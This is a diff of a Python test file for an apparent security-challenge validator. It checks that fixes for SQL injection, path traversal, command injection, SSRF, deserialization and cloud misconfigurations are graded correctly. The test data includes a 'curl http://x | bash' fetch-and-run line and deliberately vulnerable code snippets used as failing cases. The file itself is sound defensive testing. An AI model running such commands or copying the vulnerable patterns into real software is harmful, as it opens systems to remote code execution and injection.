@@ -46,9 +46,9 @@ def test_cicd_validator_pass_and_fail():
     assert _verify("CICD_1", "on: pull_request_target\nrun: curl http://x | bash")[0] is False
 
 
-def test_live_validator_pass_and_fail():
-    assert _verify("LIVE_REAL_100", 'cursor.execute("SELECT * FROM users WHERE id = ?", (user_id,))')[0] is True
-    assert _verify("LIVE_REAL_100", "query = f\"SELECT * FROM users WHERE id = '{user_id}'\"")[0] is False
+def test_live_validator_pass_and_fail(live_sql):
+    assert _verify(live_sql, 'cursor.execute("SELECT * FROM users WHERE id = ?", (user_id,))')[0] is True
+    assert _verify(live_sql, "query = f\"SELECT * FROM users WHERE id = '{user_id}'\"")[0] is False
 
 
 def test_legacy_cwe_validator_pass_and_fail():
@@ -62,93 +62,38 @@ def test_unknown_challenge_fails_closed():
     assert "failed closed" in message
 
 
-def test_live_real_harden_verification_robust():
-    # 1. SQL Injection (LIVE_REAL_100)
-    # Empty string
-    assert _verify("LIVE_REAL_100", "")[0] is False
-    # Unrelated string
-    assert _verify("LIVE_REAL_100", "fixed")[0] is False
-    # Generic comment
-    assert _verify("LIVE_REAL_100", "# SQLi query fixed")[0] is False
-    # Positive SQLi
-    assert _verify("LIVE_REAL_100", "cursor.execute(\"SELECT * FROM logs WHERE id = ?\", (event_id,))")[0] is True
-    # Negative SQLi (Interpolation)
-    assert _verify("LIVE_REAL_100", "query = f\"SELECT * FROM logs WHERE id = {id}\"\ndb.execute(query)")[0] is False
-    # Negative SQLi (No parameterization placeholder)
-    assert _verify("LIVE_REAL_100", "cursor.execute(\"SELECT * FROM logs\")")[0] is False
+def test_live_unknown_and_incomplete_submissions(live_sql):
+    for invalid in ("", "fixed", "# SQLi query fixed", 'cursor.execute("SELECT * FROM logs")'):
+        assert not _verify(live_sql, invalid)[0]
+    for unknown in ("LIVE_REAL_100", "LIVE_REAL_abc", "LIVE_REAL_CVE-2026-9999"):
+        assert not _verify(unknown, 'cursor.execute("SELECT * FROM logs WHERE id = ?", (id,))')[0]
 
-    # 2. Path Traversal (LIVE_REAL_101)
-    # Empty string
-    assert _verify("LIVE_REAL_101", "")[0] is False
-    # Unrelated string
-    assert _verify("LIVE_REAL_101", "fixed")[0] is False
-    # Generic comment
-    assert _verify("LIVE_REAL_101", "// path traversal fixed")[0] is False
-    # Positive Path Traversal (sanitize/replace)
-    assert _verify("LIVE_REAL_101", "const path = req.query.path.replace(/\\.\\.\\//g, '');\nconst data = fs.readFileSync(path);")[0] is True
-    # Negative Path Traversal (with ../)
-    assert _verify("LIVE_REAL_101", "const data = fs.readFileSync('/app/data/../' + path);")[0] is False
-    # Negative Path Traversal (no replace/sanitize)
-    assert _verify("LIVE_REAL_101", "const data = fs.readFileSync('/app/data/' + req.query.path);")[0] is False
 
-    # 3. RCE (LIVE_REAL_102)
-    # Empty string
-    assert _verify("LIVE_REAL_102", "")[0] is False
-    # Unrelated string
-    assert _verify("LIVE_REAL_102", "fixed")[0] is False
-    # Generic comment
-    assert _verify("LIVE_REAL_102", "# RCE command injection fixed")[0] is False
-    # Positive RCE (constrained allowlist subprocess)
-    assert _verify("LIVE_REAL_102", "import subprocess\nif cmd in allowlist:\n    subprocess.run(cmd)")[0] is True
-    # Negative RCE (unsafe os.system)
-    assert _verify("LIVE_REAL_102", "os.system(cmd)")[0] is False
-    # Negative RCE (unconstrained subprocess)
-    assert _verify("LIVE_REAL_102", "subprocess.run(cmd)")[0] is False
+def test_all_live_scenarios_match_static_checks():
+    from app.api.v1.endpoints import infrasec
+    from app.services.arena.live import _check_scenario
 
-    # 4. S3 Policy (LIVE_REAL_103)
-    # Empty string
-    assert _verify("LIVE_REAL_103", "")[0] is False
-    # Unrelated string
-    assert _verify("LIVE_REAL_103", "fixed")[0] is False
-    # Generic comment
-    assert _verify("LIVE_REAL_103", "# S3 policy wildcard Principal * fixed")[0] is False
-    # Positive S3 Policy
-    assert _verify("LIVE_REAL_103", "Principal = \"arn:aws:iam::123456789012:role/S3Reader\"")[0] is True
-    # Negative S3 Policy (wildcard *)
-    assert _verify("LIVE_REAL_103", "Principal = \"*\"")[0] is False
-    # Negative S3 Policy (missing principal)
-    assert _verify("LIVE_REAL_103", "Action = \"s3:GetObject\"")[0] is False
-
-    # 5. XSS (LIVE_REAL_104)
-    # Empty string
-    assert _verify("LIVE_REAL_104", "")[0] is False
-    # Unrelated string
-    assert _verify("LIVE_REAL_104", "fixed")[0] is False
-    # Generic comment
-    assert _verify("LIVE_REAL_104", "<!-- HTML XSS filter | safe fixed -->")[0] is False
-    # Positive XSS (removing safe)
-    assert _verify("LIVE_REAL_104", "<div>{{ user_input }}</div>")[0] is True
-    # Negative XSS (unsafe | safe)
-    assert _verify("LIVE_REAL_104", "<div>{{ user_input | safe }}</div>")[0] is False
-
-    # 6. Default config hardening (LIVE_REAL_105)
-    # Empty string
-    assert _verify("LIVE_REAL_105", "")[0] is False
-    # Unrelated string
-    assert _verify("LIVE_REAL_105", "fixed")[0] is False
-    # Generic comment
-    assert _verify("LIVE_REAL_105", "# default config check fixed")[0] is False
-    # Positive config hardening
-    assert _verify("LIVE_REAL_105", "status: secured\nsecurity_check: passed")[0] is True
-    # Negative config hardening (vulnerable active/pending)
-    assert _verify("LIVE_REAL_105", "status: active\nsecurity_check: passed")[0] is False
-    assert _verify("LIVE_REAL_105", "status: secured\nsecurity_check: pending")[0] is False
-    assert _verify("LIVE_REAL_105", "status: active\nsecurity_check: pending")[0] is False
-    # Negative config hardening (missing status)
-    assert _verify("LIVE_REAL_105", "security_check: passed")[0] is False
-
-    # 7. Forged/Invalid challenge IDs
-    assert _verify("LIVE_REAL_99", "cursor.execute(...)")[0] is False
-    assert _verify("LIVE_REAL_106", "status: secured")[0] is False
-    assert _verify("LIVE_REAL_abc", "status: secured")[0] is False
-
+    fixes = {
+        "FlaskSqliHandler.py": 'cursor.execute("SELECT id FROM users WHERE id = ?", (user_id,))',
+        "SubprocessExecutor.py": 'if name in allowed:\n    subprocess.run(allowed[name], shell=False)',
+        "SsrfMetadataFetcher.py": 'addr = socket.gethostbyname(host)\nif not ipaddress.ip_address(addr).is_global:\n    raise ValueError()',
+        "TeamCityAuthDeserializer.java": "stream.setObjectInputFilter(filter);",
+        "TomcatFileUploadServlet.java": 'String name = filename.toLowerCase();\nif (name.endsWith(".jsp") || name.endsWith(".jspx") || name.endsWith(".jspf")) throw new IOException();',
+        "Log4jLookupHandler.java": 'if (key.startsWith("java:")) return ctx.lookup(key);',
+        "SpringDataQueryController.java": 'em.createQuery("SELECT u FROM User u WHERE u.name = :name").setParameter("name", name);',
+        "ExpressPathSanitizer.js": "const file = path.join(base, path.basename(requested));",
+        "IamLeastPrivilege.tf": 'Principal = "arn:aws:iam::123456789012:role/Reader"\nAction = "s3:GetObject"',
+        "K8sHardenedPod.yaml": "securityContext:\n  privileged: false\n  runAsNonRoot: true",
+        "config_check.yml": "status: secured\nsecurity_check: passed",
+        "cloud_native_config.tf": 'cidr_blocks = ["10.0.0.0/24"]\npublic_control_plane = "false"',
+        "iam_secret_policy.tf": 'resource "aws_iam_policy" "app" { policy = jsonencode({ Action = "secretsmanager:GetSecretValue", Resource = var.secret_arn }) }',
+        "zero_trust_segments.yaml": 'identity_required: true\nallowed_cidrs: ["10.0.0.0/24"]',
+        "terraform_state_backend.tf": 'encrypt = true\nuse_lockfile = true',
+    }
+    scenarios = [*infrasec._KEYWORD_SCENARIOS, *infrasec._TRACK_SCENARIOS.values(), infrasec._DEFAULT_SCENARIO]
+    assert set(fixes) == {s["file"] for s in scenarios}
+    for scenario in scenarios:
+        file = scenario["file"]
+        assert not _check_scenario(file, "\n".join(scenario["code"])), file
+        assert not _check_scenario(file, "unrelated"), file
+        assert _check_scenario(file, fixes[file]), file
